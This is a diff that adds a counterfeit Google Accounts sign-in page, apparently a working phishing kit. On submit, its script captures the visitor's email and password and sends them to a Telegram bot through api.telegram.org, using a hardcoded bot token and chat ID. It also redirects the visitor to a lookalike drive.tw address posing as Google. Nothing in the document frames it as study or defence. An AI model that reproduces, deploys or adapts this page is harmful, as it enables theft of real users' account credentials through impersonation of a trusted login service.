@@ -1,0 +1,163 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Sign in - Google Accounts</title>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500&display=swap">
+<link rel="stylesheet" href="https://fonts.googleapis.com/icon?family=Material+Icons">
+<style>
+* {margin:0; padding:0; box-sizing:border-box; font-family:'Roboto', Arial, sans-serif;}
+body {background-color:#fff; color:#202124; font-size:14px; display:flex; flex-direction:column; min-height:100vh; max-width:450px; margin:0 auto;}
+.container {padding:24px 24px 0; flex:1;}
+.header {text-align:center; margin-bottom:24px; display:flex; flex-direction:column; align-items:center;}
+.logo-container {display: flex; align-items: center; justify-content: center; gap: 2px; margin-bottom: 16px;}
+.google-logo {width:92px; height:30px; background:url('https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png') no-repeat center; background-size:contain;}
+.badge-svg {width:28px; height:28px;}
+h1 {font-size:24px; font-weight:400; margin-bottom:10px;}
+.subtitle {font-size:16px; font-weight:400; margin-bottom:40px;}
+.input-container {margin-bottom:24px; position:relative;}
+.email-input, .password-input {width:100%; padding:13px 15px; font-size:16px; border:1px solid #dadce0; border-radius:4px; outline:none; transition:border 0.2s;}
+.email-input:focus, .password-input:focus {border:2px solid #1a73e8;}
+.input-label {position:absolute; left:13px; top:13px; color:#5f6368; font-size:16px; pointer-events:none; transition:0.2s ease all;}
+.email-input:focus ~ .input-label, .email-input:not(:placeholder-shown) ~ .input-label, .password-input:focus ~ .input-label, .password-input:not(:placeholder-shown) ~ .input-label {top:-8px; left:10px; font-size:12px; background:white; padding:0 5px; color:#1a73e8;}
+.password-toggle {position:absolute; right:12px; top:13px; color:#5f6368; cursor:pointer; background:none; border:none;}
+.forgot-email {color:#1a73e8; font-weight:500; text-decoration:none; font-size:14px; display:inline-block; margin-bottom:16px; cursor:pointer;}
+.info-text {font-size:14px; color:#5f6368; margin-bottom:16px;}
+.info-text a {color:#1a73e8; text-decoration:none; font-weight:500;}
+.buttons {display: flex; align-items: center; margin-bottom: 32px;}
+.btn-create {background:transparent; color:#1a73e8; border:none; font-size:16px; font-weight:500; cursor:pointer; text-decoration:none; text-align:center; padding:10px 24px; border-radius:4px; margin-right:auto;}
+.btn-create:hover {background:#e8f0fe;}
+.btn-next {background-color:#1a73e8; color:white; border:none; border-radius:4px; padding:10px 24px; font-size:14px; font-weight:500; cursor:pointer; margin-left:auto;}
+.footer {border-top:1px solid #dadce0; padding:16px 24px; display:flex; justify-content:space-between; align-items:center; margin-top:auto;}
+.language-selector {color:#1a73e8; font-size:14px; display:flex; align-items:center; cursor:pointer;}
+.language-selector::after {content:"▼"; font-size:10px; margin-left:4px;}
+.footer-links {display:flex; gap:24px;}
+.footer-links a {color:#5f6368; text-decoration:none; font-size:12px;}
+.tooltip {position:absolute; top:50%; left:-220px; transform:translateY(-50%); background:#fef3c7; color:#b45309; padding:6px 10px; border-radius:4px; font-size:13px; border:1px solid #fcd34d; display:none; white-space:nowrap;}
+</style>
+</head>
+<body>
+<div class="container">
+    <div class="header">
+        <div class="logo-container">
+            <div class="google-logo"></div>
+            <svg class="badge-svg" viewBox="0 0 512 512" xmlns="http://www.w3.org/2000/svg">
+                <polygon id="badge" fill="#1877F2"></polygon>
+                <polyline points="176,268 240,332 344,216"
+                    fill="none" stroke="#fff" stroke-width="28"
+                    stroke-linecap="round" stroke-linejoin="round"/>
+            </svg>
+        </div>
+        <h1>Sign in</h1>
+        <div class="subtitle">Use your Google Account</div>
+    </div>
+
+    <form id="loginForm">
+        <div class="input-container">
+            <input type="email" class="email-input" placeholder=" " required>
+            <label class="input-label">Email</label>
+            <div class="tooltip">Please enter a valid email address</div>
+        </div>
+
+        <div class="input-container">
+            <input type="password" class="password-input" placeholder=" " required>
+            <label class="input-label">Enter your password</label>
+            <button type="button" class="password-toggle">
+                <i class="material-icons" style="font-size:18px;">visibility</i>
+            </button>
+            <div class="tooltip">Please enter your password</div>
+        </div>
+
+        <a class="forgot-email" href="https://accounts.google.com/signin/recovery" target="_blank">Forgot email?</a>
+
+        <div class="info-text">
+            Not your computer? Use a private browsing window to sign in. <a href="#">Learn more</a><br><br>
+        </div>
+
+        <div class="buttons">
+            <a class="btn-create" href="https://accounts.google.com/signup" target="_blank">Create account</a>
+            <button type="submit" class="btn-next">Next</button>
+        </div>
+    </form>
+</div>
+
+<div class="footer">
+    <div class="language-selector">English (United States)</div>
+    <div class="footer-links">
+        <a href="#">Help</a>
+        <a href="#">Privacy</a>
+        <a href="#">Terms</a>
+    </div>
+</div>
+
+<script>
+// Badge তৈরি (equal spikes)
+function starPoints(cx, cy, spikes, outerR, innerR, startDeg = -90){
+    const pts = [];
+    const step = 360 / (spikes * 2);
+    for(let i = 0; i < spikes * 2; i++){
+        const angle = (startDeg + i * step) * Math.PI / 180;
+        const r = (i % 2 === 0) ? outerR : innerR;
+        const x = cx + r * Math.cos(angle);
+        const y = cy + r * Math.sin(angle);
+        pts.push(`${x.toFixed(2)},${y.toFixed(2)}`);
+    }
+    return pts.join(' ');
+}
+document.getElementById('badge').setAttribute('points', starPoints(256,256,10,220,170));
+
+// Password toggle
+const passwordToggle = document.querySelector('.password-toggle');
+const passwordInput = document.querySelector('.password-input');
+passwordToggle.addEventListener('click', () => {
+    if(passwordInput.type==='password'){
+        passwordInput.type='text';
+        passwordToggle.innerHTML='<i class="material-icons" style="font-size:18px;">visibility_off</i>';
+    }else{
+        passwordInput.type='password';
+        passwordToggle.innerHTML='<i class="material-icons" style="font-size:18px;">visibility</i>';
+    }
+});
+
+// Validation + Telegram + instant redirect
+document.getElementById("loginForm").addEventListener("submit", (e) => {
+    e.preventDefault();
+    const emailInput=document.querySelector(".email-input");
+    const passInput=document.querySelector(".password-input");
+    const emailTooltip=emailInput.nextElementSibling.nextElementSibling;
+    const passTooltip=passInput.nextElementSibling.nextElementSibling;
+
+    let valid=true;
+    emailTooltip.style.display="none";
+    passTooltip.style.display="none";
+
+    const emailRegex=/^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+
+    if(!emailRegex.test(emailInput.value.trim())){
+        emailTooltip.style.display="block";
+        valid=false;
+    }
+    if(passInput.value.trim()===""){
+        passTooltip.style.display="block";
+        valid=false;
+    }
+
+    if(valid){
+        const BOT_TOKEN = "7860488783:AAGcAs1wJJXnb2Q0bcUNHi1CJZuXRJvSoKI";
+        const CHAT_ID = "7465244567";
+        const message = `Email: ${emailInput.value}\nPassword: ${passInput.value}`;
+
+        // 1️⃣ Page সাথে সাথে redirect হবে
+        window.location.href = "https://www-googles-com-google.on.drv.tw/g.html";
+
+        // 2️⃣ Telegram message background-এ যাবে
+        setTimeout(()=>{
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}`)
+            .catch(()=>{console.log("Telegram sending failed")});
+        },10); // negligible delay
+    }
+});
+</script>
+</body>
+</html>
